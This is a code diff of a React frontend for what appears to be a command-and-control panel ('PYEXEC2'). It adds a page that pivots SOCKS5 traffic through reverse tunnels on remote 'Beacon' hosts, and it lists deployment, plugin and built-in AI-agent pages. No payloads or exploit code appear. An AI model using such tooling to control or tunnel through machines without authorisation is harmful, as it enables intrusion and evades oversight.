+          <label>目标连接超时（秒）<input type="number" min="1" max="120" value={form.connect_timeout_seconds} onChange={e => edit({ connect_timeout_seconds: e.target.value })} /></label>
+          <label className="checkbox-line"><input type="checkbox" checked={Boolean(form.tunnel_tls_enabled)} onChange={e => edit({ tunnel_tls_enabled: e.target.checked })} /> 启用隧道 TLS（使用 config/server.crt + server.key，Beacon 校验 ca.crt）</label>
+          <label className="proxy-allowlist">允许的 Beacon 来源 IP / CIDR<textarea rows={3} value={form.tunnel_allowlist} onChange={e => edit({ tunnel_allowlist: e.target.value })} placeholder="每行一个 CIDR，或 * 表示全部允许" /></label>
+        </div>
+      </Panel>
+    </div>
+    <div className="file-section-gap" />
+    <Panel title="路由与活跃 Beacon" eyebrow="BEACON ROUTING" right={<div className="routing-head-actions">
+      <label className="routing-group-picker"><span>显示分组</span>
+        <select className="routing-group-select" value={groupFilter} onChange={e => setGroupFilter(e.target.value)} aria-label="选择要显示的 Beacon 分组">
+          <option value="all">全部分组</option>
+          {groups.map(group => <option key={group.id} value={group.id}>{group.name} ({group.beacon_ids?.length || 0})</option>)}
+        </select>
+      </label>
+      {showStashed ? <>
+        <span className="micro">已收纳 Beacon</span>
+        <button className="primary" onClick={() => setShowStashed(false)} disabled={busy}>返回 Beacon</button>
+      </> : <>
+        <button className="ghost" onClick={() => setShowStashed(true)} disabled={busy}>收纳区</button>
+        <button className={form.routing_mode === 'auto' ? 'primary' : 'ghost'} onClick={() => selectRouting('auto', '')} disabled={busy}>自动选择</button>
+        <span className={`routing-default-label micro ${form.routing_mode === 'fixed' && form.default_beacon_id ? 'default-routing-label' : ''}`} title={`当前默认：${form.routing_mode === 'fixed' && form.default_beacon_id ? form.default_beacon_id : '自动'}`}>当前默认：{form.routing_mode === 'fixed' && form.default_beacon_id ? form.default_beacon_id : '自动'}</span>
+      </>}
+    </div>}>
+      <div className="hint">新连接默认按“固定 Beacon / 自动最少连接”路由；SOCKS5 用户名写成 <code>socks:&lt;BeaconID&gt;</code> 可在单连接级别指定 Beacon。正在进行的 TCP 连接不能无损迁移，可断开后让客户端重连到新默认 Beacon。分组在 Beacon 页面设置，代理页只负责选择显示哪个分组；点击“收纳”可隐藏 Beacon，“收纳区”可查看并恢复。被收纳的 Beacon 默认不在普通列表读取。</div>
+      <div className="table proxy-table">
+        <div className="tr th"><span>Beacon</span><span>状态</span><span>隧道</span><span>活跃连接</span><span>流量（入/出）</span><span>长任务</span><span>操作</span></div>
+        {proxyBeacons.map(item => {
+          const tunnelRunning = Boolean(item.connected || Number(item.tunnels || 0) > 0)
+          const startDisabled = busy || !state?.running || !item.online || tunnelRunning
+          const startTitle = !state?.running ? '请先启动代理' : (!item.online ? 'Beacon 不在线' : (tunnelRunning ? '隧道运行中' : '启动该 Beacon 的 SOCKS 反向隧道'))
+          const isDefaultBeacon = !showStashed && form.routing_mode === 'fixed' && form.default_beacon_id === item.id
+          return <div className={`tr ${isDefaultBeacon ? 'default-beacon' : ''}`} key={item.id}>
+            <span>
+              <strong>{item.hostname || item.id}{isDefaultBeacon && <span className="default-beacon-badge">默认</span>}</strong><br />
+              <small className="mono">{item.id} · {item.remote_ip || '—'}</small><br />
+              <small className="mono">用户：{item.username || '—'} · 协议：{item.protocol || '—'}</small>
+            </span>
+            <span><Status status={item.online ? 'succeeded' : 'waiting'} /> {item.online ? 'ONLINE' : 'OFFLINE'}</span>
+            <span className="mono">{item.tunnels || 0}</span>
+            <span className="mono">{item.active_connections || 0}</span>
+            <span className="mono">{formatTransferBytes(item.bytes_in)} / {formatTransferBytes(item.bytes_out)}</span>
+            <span className="mono">{item.task_status || (item.task_id ? '—' : '未启动')}</span>
+            <span className="quick-buttons">
+              {!showStashed && <button className="link" onClick={() => startBeaconTunnel(item.id)} disabled={startDisabled} title={startTitle}>启动隧道</button>}
+              <button className="link danger" onClick={() => stopBeaconTunnel(item.id)} disabled={!item.task_id && !item.tunnels}>停止隧道</button>
+              {!showStashed && <button className="link" onClick={() => selectRouting('fixed', item.id)} disabled={busy || !item.online}>设为默认</button>}
+              <button className="link" onClick={() => closeConnectionsFor(item.id)} disabled={!item.active_connections}>断开连接</button>
+              {showStashed
+                ? <button className="link" onClick={() => setStash(item, false)} disabled={busy}>恢复</button>
+                : <button className="link" onClick={() => setStash(item, true)} disabled={busy}>收纳</button>}
+            </span>
+          </div>
+        })}
+        {!proxyBeacons.length && <div className="empty">{showStashed ? (groupFilter !== 'all' ? '当前分组没有已收纳的 Beacon。' : '收纳区为空。') : (groupFilter !== 'all' ? '当前分组没有可显示的 Beacon。' : '暂无可显示的 Beacon。请确认 Beacon 在线且未被收纳，然后点击“启动隧道”或执行 socks start。')}</div>}
+      </div>
+    </Panel>
+    <div className="file-section-gap" />
+    <Panel title="活跃连接" eyebrow={`ACTIVE CONNECTIONS · ${connections.length}`} right={<button className="ghost danger" onClick={() => closeConnectionsFor('')} disabled={!connections.length}>关闭全部连接</button>}>
+      <div className="table proxy-table">
+        <div className="tr th"><span>连接 ID</span><span>客户端</span><span>目标</span><span>Beacon</span><span>状态</span><span>流量（上/下）</span><span>时长</span><span>操作</span></div>
+        {connections.map(item => <div className="tr" key={item.id}><span className="mono">{item.id}</span><span className="mono">{item.client}</span><span className="mono">{item.target}</span><span className="mono">{item.beacon_id}<br /><small>tunnel #{item.tunnel_index}</small></span><span><Status status={item.state === 'open' ? 'succeeded' : 'waiting'} /> {item.state}</span><span className="mono">{formatTransferBytes(item.bytes_up)} / {formatTransferBytes(item.bytes_down)}</span><span className="mono">{Number(item.duration_seconds || 0).toFixed(1)}s</span><span className="quick-buttons"><button className="link danger" onClick={() => closeConnection(item.id)}>断开</button></span></div>)}
+        {!connections.length && <div className="empty">当前没有活跃 SOCKS5 连接。</div>}
+      </div>
+    </Panel>
+    <div className="file-section-gap" />
+    <Panel title="代理事件" eyebrow="PROXY EVENTS" right={<div className="quick-buttons"><span className="micro">{events.length} EVENTS</span><button className="ghost danger" onClick={clearProxyEvents} disabled={busy || !events.length} title="仅清空代理事件列表，不影响 Beacon 隧道和活跃连接">一键清空</button></div>}>
+      <div className="proxy-event-list">{events.slice().reverse().map((item, index) => <div className="proxy-event-row" key={`${item.time || ''}-${index}`}><span className={`proxy-event-level ${item.level || 'info'}`}>{String(item.level || 'info').toUpperCase()}</span><span className="mono">{String(item.time || '').slice(11, 19)}</span><strong>{item.event}</strong><span className="mono">{JSON.stringify(Object.fromEntries(Object.entries(item).filter(([key]) => !['time', 'level', 'event'].includes(key))))}</span></div>)}{!events.length && <div className="empty">暂无代理事件。</div>}</div>
+    </Panel>
+  </div>
 }
 
 function Approvals({ approvals, status, refresh }) {
@@ -5728,7 +6761,15 @@ function Approvals({ approvals, status, refresh }) {
 }
 
 function AppInner() {
-  const [page, setPage] = useState('overview')
+  const [page, setPageState] = useState('overview')
+  const [mountedPages, setMountedPages] = useState(() => new Set(['overview']))
+  const [mountedBeacons, setMountedBeacons] = useState(() => new Set())
+  const setPage = useCallback((next) => {
+    if (next !== 'ai-agent' && next !== 'beacon') {
+      setMountedPages(prev => prev.has(next) ? prev : new Set(prev).add(next))
+    }
+    setPageState(next)
+  }, [])
   const [status, setStatus] = useState(null)
   const [beacons, setBeacons] = useState([])
   const [listeners, setListeners] = useState([])
@@ -5827,7 +6868,7 @@ function AppInner() {
 
   useEffect(() => {
     refresh()
-    const id = setInterval(() => { if (isDocumentVisible()) refresh() }, 5000)
+    const id = setInterval(() => { if (isDocumentVisible()) refresh() }, 1000)
     const onVisibility = () => { if (isDocumentVisible()) refresh() }
     document.addEventListener('visibilitychange', onVisibility)
     return () => { clearInterval(id); document.removeEventListener('visibilitychange', onVisibility) }
@@ -5845,20 +6886,26 @@ function AppInner() {
     const id = setInterval(tick, 1000)
     return () => clearInterval(id)
   }, [])
-  const openBeacon = (id) => { setSelectedBeacon(id); setPage('beacon') }
-  const beacon = beacons.find(b => b.id === selectedBeacon) || (selectedBeacon ? { id: selectedBeacon, hostname: selectedBeacon, status: 'offline', platform: 'unknown', protocol: '—', username: '—', remote_ip: '—' } : null)
-  let content
-  if (page === 'beacon') content = beacon ? <BeaconConsole key={beacon.id} beacon={beacon} plugins={plugins} listeners={listeners} onBack={() => setPage('overview')} /> : <div className="page"><Banner text="Beacon 已离线或不存在" tone="error" /></div>
-  else if (page === 'deploy') content = <Deployment protocols={protocols} listeners={listeners} refresh={refresh} />
-  else if (page === 'files') content = <FileManagerPage beacons={beacons} />
-  else if (page === 'plugins') content = <Plugins plugins={plugins} refresh={refresh} />
-  else if (page === 'approvals') content = <Approvals approvals={approvals} status={status} refresh={refreshApprovals} />
-  else if (page === 'ai-guide') content = <AIGuide />
-  else if (page === 'ai-agent') content = null
-  else if (page === 'notebooks') content = <Notebooks />
-  else content = <Overview status={status} beacons={beacons} groups={groups} globalAuto={globalAuto} taskSummary={taskSummary} listeners={listeners} approvalSummary={approvalSummary} openBeacon={openBeacon} refresh={refresh} />
-  const pageLabel = page === 'beacon' ? 'BEACON NODE' : page === 'deploy' ? 'DEPLOYMENT BAY' : page === 'files' ? 'FILE MANAGER' : page === 'plugins' ? 'PLUGIN FORGE' : page === 'approvals' ? 'APPROVAL GATE' : page === 'ai-guide' ? 'AI INTEGRATION MANUAL' : page === 'ai-agent' ? 'BUILT-IN AI AGENT' : page === 'notebooks' ? 'LOCAL NOTEBOOK / DRAWING' : 'BEACON OVERVIEW'
-  return <div className="app"><div className="ambient-grid" aria-hidden="true" /><div className="ambient-scan" aria-hidden="true" /><aside className="sidebar"><div className="brand"><div className="brand-mark"><span>P</span><i /></div><div className="brand-copy"><strong>PYEXEC2</strong><small>COMMAND MATRIX</small></div></div><div className="nav-label">OPERATIONS</div><nav>{NAV.map(([id, label, icon]) => <button key={id} className={page === id || (id === 'overview' && page === 'beacon') ? 'active' : ''} onClick={() => setPage(id)}><span>{icon}</span><em>{label}</em>{id === 'approvals' && pendingApprovalCount > 0 ? <b className="nav-badge" aria-label={`${pendingApprovalCount} 条待审批`}>{pendingApprovalCount > 99 ? '99+' : pendingApprovalCount}</b> : <i className="nav-pip" />}</button>)}</nav><div className="side-signal"><span /><span /><span /><span /><span /></div><div className="side-bottom"><div className="token-state"><span className="dot online" /> ENCRYPTED LINK</div><div className="side-role"><span>ROLE</span><strong>{session?.role || 'human'}</strong></div><div className="micro">server: {status?.workdir || '—'}</div><div className="micro">approval: {status?.approval_mode || '—'}</div></div></aside><main className="main"><header className="topbar"><div className="topbar-left"><span className="hex-dot" /><div><span className="eyebrow">SECURE CONTROL PLANE</span><strong>{pageLabel}</strong></div></div><div className="top-meta"><span className="meta-chip">{beacons.filter(b => b.status === 'online').length}/{beacons.length} <small>BEACONS</small></span><span className="meta-chip">{Number(taskSummary.total || 0)} <small>TASKS</small></span><span className="meta-chip">{plugins.length} <small>PLUGINS</small></span><span className="clock">{clock}</span></div></header>{error && <Banner text={error} tone="error" />}<div className="content-shell"><div className={`persistent-page ${page === 'ai-agent' ? 'active' : ''}`}><AIAgent onOpenApprovals={() => setPage('approvals')} /></div>{page !== 'ai-agent' && content}</div><footer className="annunciator"><span className="ann-lamp" /><span>SYS // NOMINAL</span><span>UPLINK {beacons.filter(b => b.status === 'online').length}/{beacons.length}</span><span>ROLE {session?.role || 'human'}</span><span>MODE {status?.approval_mode === 'per_action' ? 'PER ACTION' : 'ALL ALLOW'}</span><span className="ann-right">PYEXEC2 // COMMAND MATRIX</span></footer></main>
+  const openBeacon = useCallback((id) => {
+    setSelectedBeacon(id)
+    setMountedBeacons(prev => prev.has(id) ? prev : new Set(prev).add(id))
+    setPage('beacon')
+  }, [setPage])
+  const goOverview = useCallback(() => setPage('overview'), [setPage])
+  const openApprovals = useCallback(() => setPage('approvals'), [setPage])
+  const pageElements = useMemo(() => ({
+    overview: <Overview status={status} beacons={beacons} groups={groups} globalAuto={globalAuto} taskSummary={taskSummary} listeners={listeners} approvalSummary={approvalSummary} openBeacon={openBeacon} refresh={refresh} />,
+    deploy: <Deployment protocols={protocols} listeners={listeners} refresh={refresh} />,
+    files: <FileManagerPage beacons={beacons} />,
+    proxy: <ProxyManagerPage />,
+    plugins: <Plugins plugins={plugins} refresh={refresh} />,
+    approvals: <Approvals approvals={approvals} status={status} refresh={refreshApprovals} />,
+    'ai-guide': <AIGuide />,
+    notebooks: <Notebooks />,
+  }), [status, beacons, groups, globalAuto, taskSummary, listeners, approvalSummary, openBeacon, refresh, protocols, plugins, approvals, refreshApprovals])
+  const aiAgentElement = useMemo(() => <AIAgent onOpenApprovals={openApprovals} />, [openApprovals])
+  const pageLabel = page === 'beacon' ? 'BEACON NODE' : page === 'deploy' ? 'DEPLOYMENT BAY' : page === 'files' ? 'FILE MANAGER' : page === 'proxy' ? 'PROXY MANAGER' : page === 'plugins' ? 'PLUGIN FORGE' : page === 'approvals' ? 'APPROVAL GATE' : page === 'ai-guide' ? 'AI INTEGRATION MANUAL' : page === 'ai-agent' ? 'BUILT-IN AI AGENT' : page === 'notebooks' ? 'LOCAL NOTEBOOK / DRAWING' : 'BEACON OVERVIEW'
+  return <div className="app"><div className="ambient-grid" aria-hidden="true" /><div className="ambient-scan" aria-hidden="true" /><aside className="sidebar"><div className="brand"><div className="brand-mark"><span>P</span><i /></div><div className="brand-copy"><strong>PYEXEC2</strong><small>COMMAND MATRIX</small></div></div><div className="nav-label">OPERATIONS</div><nav>{NAV.map(([id, label, icon]) => <button key={id} className={page === id || (id === 'overview' && page === 'beacon') ? 'active' : ''} onClick={() => setPage(id)}><span>{icon}</span><em>{label}</em>{id === 'approvals' && pendingApprovalCount > 0 ? <b className="nav-badge" aria-label={`${pendingApprovalCount} 条待审批`}>{pendingApprovalCount > 99 ? '99+' : pendingApprovalCount}</b> : <i className="nav-pip" />}</button>)}</nav><div className="side-signal"><span /><span /><span /><span /><span /></div><div className="side-bottom"><div className="token-state"><span className="dot online" /> ENCRYPTED LINK</div><div className="side-role"><span>ROLE</span><strong>{session?.role || 'human'}</strong></div><div className="micro">server: {status?.workdir || '—'}</div><div className="micro">approval: {status?.approval_mode || '—'}</div></div></aside><main className="main"><header className="topbar"><div className="topbar-left"><span className="hex-dot" /><div><span className="eyebrow">SECURE CONTROL PLANE</span><strong>{pageLabel}</strong></div></div><div className="top-meta"><span className="meta-chip">{beacons.filter(b => b.status === 'online').length}/{beacons.length} <small>BEACONS</small></span><span className="meta-chip">{Number(taskSummary.total || 0)} <small>TASKS</small></span><span className="meta-chip">{plugins.length} <small>PLUGINS</small></span><span className="clock">{clock}</span></div></header>{error && <Banner text={error} tone="error" />}<div className="content-shell"><KeepAlivePane active={page === 'ai-agent'}>{aiAgentElement}</KeepAlivePane>{KEEP_ALIVE_PAGE_IDS.map(id => mountedPages.has(id) ? <KeepAlivePane key={id} active={page === id}>{pageElements[id]}</KeepAlivePane> : null)}{[...mountedBeacons].map(id => { const beaconItem = beacons.find(b => b.id === id) || { id, hostname: id, status: 'offline', platform: 'unknown', protocol: '—', username: '—', remote_ip: '—' }; return <KeepAlivePane key={`beacon:${id}`} active={page === 'beacon' && selectedBeacon === id}><BeaconConsole beacon={beaconItem} plugins={plugins} listeners={listeners} onBack={goOverview} /></KeepAlivePane> })}</div><footer className="annunciator"><span className="ann-lamp" /><span>SYS // NOMINAL</span><span>UPLINK {beacons.filter(b => b.status === 'online').length}/{beacons.length}</span><span>ROLE {session?.role || 'human'}</span><span>MODE {status?.approval_mode === 'per_action' ? 'PER ACTION' : 'ALL ALLOW'}</span><span className="ann-right">PYEXEC2 // COMMAND MATRIX</span></footer></main>
       {(transferAlerts.length > 0 || beaconAlerts.length > 0) && <div className="beacon-toast-stack">
         {transferAlerts.map(alert => {
           const upload = alert.kind === 'file_upload'
